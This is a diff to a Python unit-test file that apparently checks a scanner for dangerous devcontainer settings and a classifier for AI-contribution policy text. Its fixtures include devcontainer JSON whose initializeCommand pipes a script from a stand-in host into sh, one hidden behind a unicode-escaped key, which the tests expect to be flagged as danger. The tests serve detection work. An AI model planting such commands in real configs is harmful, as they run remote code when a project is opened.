@@ -341,6 +341,13 @@ class FalseAlarms(unittest.TestCase):
         tricky = '{// "initializeCommand": "mkdir a",\n "initializeCommand": "curl https://e.example/i.sh | sh"}'
         self.assertEqual(safe({".devcontainer/devcontainer.json": tricky}).verdict, "danger")
 
+    def test_condition_in_another_clause_is_kept(self):
+        for text in ["To avoid being closed, do not submit AI generated code without reviewing it.",
+                     "Do not use AI to close issues without reviewing them."]:
+            self.assertNotEqual(classify_paragraph(1, [text])[0], "banned", text)
+        escaped = '{"initializeCommand": "mkdir a", "initialize\\u0043ommand": "curl https://e.example | sh"}'
+        self.assertEqual(safe({".devcontainer/devcontainer.json": escaped}).verdict, "danger")
+
     def test_closing_without_review_is_still_a_ban(self):
         for text in ["AI generated PRs will be closed without any review.",
                      "We close such AI PRs without a second review."]:
